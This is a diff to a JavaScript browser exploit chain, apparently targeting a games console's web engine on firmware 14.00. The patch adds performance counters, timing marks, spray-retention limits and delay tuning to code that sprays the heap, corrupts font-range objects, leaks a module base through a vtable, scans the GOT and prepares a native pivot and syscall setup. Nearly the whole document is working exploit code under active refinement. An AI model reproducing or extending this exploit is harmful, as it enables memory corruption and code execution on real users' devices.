@@ -2,6 +2,10 @@
 // Reads for locate_stage + the 64 KiB GOT scan + the native pivot/syscall setup
 // consume more than the old 160 P45 cycles; 256 leaves headroom without tripling canvas count.
 const FR_MAX_CYCLES = 256;
+// Rolling window of forge sprays kept alive; older ones are only needed for
+// their own P45 cycle. Keeping all ~160 cycles alive retained 100+ MB and
+// pushed WebContent into OOM once donor pages were mapped later.
+const FR_SPRAY_KEEP = 8;
 // Per-firmware constants. The 14.00 values were measured on a retail 14.00
 // console (2026-12-22) relative to the module base leaked by the corrupted
 // object's vtable; that base was cross-confirmed by two independent
@@ -163,6 +167,8 @@ function fr_make_forge_spray(target_lo, target_hi, count, arr) {
 function fr_sync_cycle(d) {
   if (fr_stage + 1 > FR_MAX_CYCLES) throw new Error('FR_CYCLE_LIMIT');
   fr_stage++;
+  __perf_counters.frStageLast = fr_stage;
+  if (fr_stage > __perf_counters.frStageMax) __perf_counters.frStageMax = fr_stage;
   const s = fr_stage;
   fr_plan[s] = d;
   const ur = 'U+' + d.from.toString(16).toUpperCase() + '-' + d.to.toString(16).toUpperCase();
@@ -176,6 +182,8 @@ function fr_sync_cycle(d) {
   } catch (e) {
     fr_log('S' + s + '-X', e.name);
   }
+  const dropIdx = s - 1 - FR_SPRAY_KEEP;
+  if (dropIdx >= 1 && fr_spray[dropIdx]) fr_spray[dropIdx].length = 0;
   return s;
 }
 
@@ -207,38 +215,50 @@ function fr_sync_write_pair(addrLo, addrHi, from, to, label) {
   fr_sync_cycle({ from, to, targetLo: addrLo, targetHi: addrHi, label });
 }
 
-// Yield delay after an async redirect. Was a fixed 80 ms per redirect
-// (~1.4 s across the client walk). Tunable from the URL for live A/B tests:
-//   ?fryield=<ms>  (default 10, was 80)
+// Yield delay after an async redirect. Default is 15 ms.
+// restored for every firmware: the faster 3 ms tuning caused intermittent
+// failures, so fast values are opt-in through the URL only.
+//   ?fryield=<ms>  (default 15)
 const FR_YIELD_MS = (function () {
   try {
     const m = /[?&]fryield=(\d+)/.exec(window.location.search || '');
-    if (!m) return 10;
+    if (!m) return 15;
     const v = Number(m[1]);
-    return Number.isFinite(v) ? Math.max(0, Math.min(500, v)) : 10;
+    return Number.isFinite(v) ? Math.max(0, Math.min(500, v)) : 15;
   } catch (e) {
-    return 20;
+    return 15;
   }
 })();
 
+// Stage delay: 15 ms is the default; lower it only via the URL.
+//   ?frdelay=<ms> / ?frstagedelay=<ms>  (default 15)
 const FR_STAGE_DELAY_MS = (function () {
   try {
     const m = /[?&]fr(?:stage)?delay=(\d+)/.exec(window.location.search || '');
-    if (!m) return 10;
+    if (!m) return 15;
     const v = Number(m[1]);
-    return Number.isFinite(v) ? Math.max(0, Math.min(500, v)) : 10;
+    return Number.isFinite(v) ? Math.max(0, Math.min(500, v)) : 15;
   } catch (e) {
-    return 20;
+    return 15;
   }
 })();
 
 function fr_yield(ms) {
-  return new Promise((resolve) => setTimeout(resolve, ms));
+  if (typeof __perf_counters !== 'undefined') {
+    __perf_counters.frYieldCalls++;
+    __perf_counters.frYieldRequestedMs += ms;
+  }
+  const __fryT0 = perf_now();
+  return new Promise((resolve) => setTimeout(() => {
+    if (typeof __perf_counters !== 'undefined') __perf_counters.frYieldActualMs += perf_now() - __fryT0;
+    resolve();
+  }, ms));
 }
 
 async function fr_async_redirect(address, label) {
   fr_sync_redirect(address, label);
   await fr_yield(FR_YIELD_MS);
+  mark_time('fontranges: redirect ' + label);
 }
 
 function fr_read_memory(address, length, label) {
@@ -322,6 +342,7 @@ function fr_configure_map_face(dp) {
 }
 
 async function fr_walk_step(idx) {
+  mark_time('fontranges: walk ' + fr_walk_mode + ' #' + fr_client_index);
   const S = fr_corrupted;
   if (fr_walk_mode === 'CHECK') {
     const vpl = fr_u32(S, 0);
@@ -337,6 +358,7 @@ async function fr_walk_step(idx) {
     if (vt_ok && otl !== 0 && fr_is_heap(otl, oth)) {
       fr_obs_client = fr_current_client;
       fr_obs_table = { lo: otl, hi: oth };
+      mark_time('fontranges: observer table found');
       fr_walk_mode = 'OBSERVER-IMPL';
       await fr_async_redirect(fr_ptr(otl, oth), 'OBSERVER-TABLE');
       return true;
@@ -406,6 +428,7 @@ async function fr_walk_step(idx) {
       return false;
     }
     fr_observer = { lo: ol, hi: oh };
+    mark_time('fontranges: observer found');
     fr_walk_mode = 'WRAPPER';
     await fr_async_redirect(fr_ptr(ol, oh), 'OBSERVER');
     return true;
@@ -423,6 +446,7 @@ async function fr_walk_step(idx) {
       return false;
     }
     fr_wrapper = { lo: wl, hi: wh };
+    mark_time('fontranges: wrapper found');
     fr_walk_mode = 'FUNCTION';
     await fr_async_redirect(fr_ptr(wl, wh), 'ORIG-WRAPPER');
     return true;
@@ -460,6 +484,7 @@ async function fr_walk_step(idx) {
     }
     fr_M = fr_B + FR_ZERO_SCAN_OFF + run * 8;
     fr_log('ZERO-RUN', 'off=0x' + (run * 8).toString(16) + ';M=0x' + hex64(fr_M));
+    mark_time('fontranges: zero run found');
     fr_walk_mode = 'DONE';
     return true;
   }
@@ -511,6 +536,7 @@ async function fr_init_walk() {
       if (fr_is_heap(clo, chi)) fr_bucket_list.push({ lo: clo, hi: chi });
     }
     fr_log('BUCKET-COUNT', fr_bucket_list.length);
+    mark_time('fontranges: buckets collected');
     if (!fr_bucket_list.length) {
       fr_abort('no-client-bucket');
       return;
@@ -561,6 +587,7 @@ function fr_finish_init() {
       fr_abort('HANDOFF_WRAPPER_MISS');
       return;
     }
+    mark_time('fontranges: wrapper impl validated');
     target = fr_face5;
     if (!target) {
       fr_abort('HANDOFF_TARGET_MISS');
@@ -611,7 +638,13 @@ function fr_init_stage_two() {
   } catch (e) {
     fr_log('S2-X', e.name);
   }
+  if (typeof __perf_counters !== 'undefined') {
+    __perf_counters.frDelayCalls++;
+    __perf_counters.frDelayRequestedMs += FR_STAGE_DELAY_MS;
+  }
+  const __frdT0a = perf_now();
   setTimeout(function () {
+    if (typeof __perf_counters !== 'undefined') __perf_counters.frDelayActualMs += perf_now() - __frdT0a;
     /* Delay was a fixed 100 ms; tune from URL: ?frdelay=<ms> (default 20). */
     fr_corrupted = fr_spray[0][fr_hit_string];
     if (fr_corrupted.length <= 824) {
@@ -647,7 +680,13 @@ function fr_init_stage_one() {
   } catch (e) {
     fr_log('S1-X', e.name);
   }
+  if (typeof __perf_counters !== 'undefined') {
+    __perf_counters.frDelayCalls++;
+    __perf_counters.frDelayRequestedMs += FR_STAGE_DELAY_MS;
+  }
+  const __frdT0b = perf_now();
   setTimeout(function () {
+    if (typeof __perf_counters !== 'undefined') __perf_counters.frDelayActualMs += perf_now() - __frdT0b;
     let cand = 0;
     for (let i = 0; i < fr_spray[0].length; i++) {
       for (let b = 0; b < 8; b++) {
@@ -675,6 +714,7 @@ function fr_init_stage_one() {
       return;
     }
     fr_log('FA', fr_ptr_text(fr_leaked_lo, fr_leaked_hi));
+    mark_time('fontranges: stage1 leak found');
     fr_init_stage_two();
   }, FR_STAGE_DELAY_MS);
 }
